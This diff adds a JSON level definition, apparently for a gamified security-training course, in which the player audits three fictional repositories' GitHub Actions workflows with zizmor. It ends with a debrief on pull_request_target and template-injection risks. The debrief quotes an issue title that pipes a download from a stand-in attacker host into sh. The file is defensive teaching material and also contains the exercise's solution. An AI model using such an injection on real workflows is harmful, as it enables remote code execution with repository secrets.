@@ -1,0 +1,68 @@
+{
+  "slug": "pwn-request",
+  "number": 68,
+  "title": "Pwn Request",
+  "tagline": "A workflow that runs a stranger's code with your secrets.",
+  "world": "quillmoor",
+  "briefing": "Every repository has a `.github/workflows/` folder: GitHub Actions jobs that run on pull requests, issues, releases. Some triggers run with the repository's secrets and write access, even when a stranger opened the pull request.\n\n`zizmor` audits workflows for patterns like that. Your shell already has `GH_HOST` and a read-only `GH_TOKEN`, so `zizmor owner/repo` audits a repository on Quillmoor's server. Audit the SDK, the docs and the website (`cat repos.txt` lists them).",
+  "tools": [
+    "zizmor"
+  ],
+  "unlocks": [
+    "zizmor"
+  ],
+  "par": 3,
+  "objectives": [
+    {
+      "id": "sdk",
+      "text": "Audit the SDK's workflows",
+      "xp": 30,
+      "goal": {
+        "type": "audit",
+        "repo": "quillmoor/sdk-python",
+        "audit": "dangerous-triggers"
+      },
+      "hint": "zizmor quillmoor/sdk-python",
+      "command": "zizmor quillmoor/sdk-python"
+    },
+    {
+      "id": "docs",
+      "text": "Audit the docs repository",
+      "xp": 30,
+      "goal": {
+        "type": "audit",
+        "repo": "quillmoor/docs",
+        "audit": "template-injection"
+      },
+      "hint": "zizmor quillmoor/docs",
+      "command": "zizmor quillmoor/docs"
+    },
+    {
+      "id": "site",
+      "text": "Audit the website repository",
+      "xp": 20,
+      "goal": {
+        "type": "audit",
+        "repo": "quillmoor/website"
+      },
+      "hint": "zizmor quillmoor/website",
+      "command": "zizmor quillmoor/website"
+    }
+  ],
+  "solution": [
+    "zizmor quillmoor/sdk-python",
+    "zizmor quillmoor/docs",
+    "zizmor quillmoor/website"
+  ],
+  "debrief": "Two of three repositories have workflows a stranger can abuse:\n\n- **sdk-python** runs on `pull_request_target`, which gives the job the repository's secrets and a write token even for pull requests from forks. If the job then checks out and builds the pull request's code, anyone can open a pull request and run code with those secrets. People call it a \"pwn request\".\n- **docs** puts `${{ github.event.issue.title }}` straight into a shell command. An issue titled `\"; curl attacker.example | sh; \"` runs that command.\n\nThe website's workflow is clean. zizmor found these from the YAML alone, without running anything.",
+  "learnMore": [
+    {
+      "label": "Security considerations",
+      "href": "/reference/security-considerations"
+    },
+    {
+      "label": "Building your own ASM stack",
+      "href": "/guides/building_your_own_asm_stack"
+    }
+  ]
+}
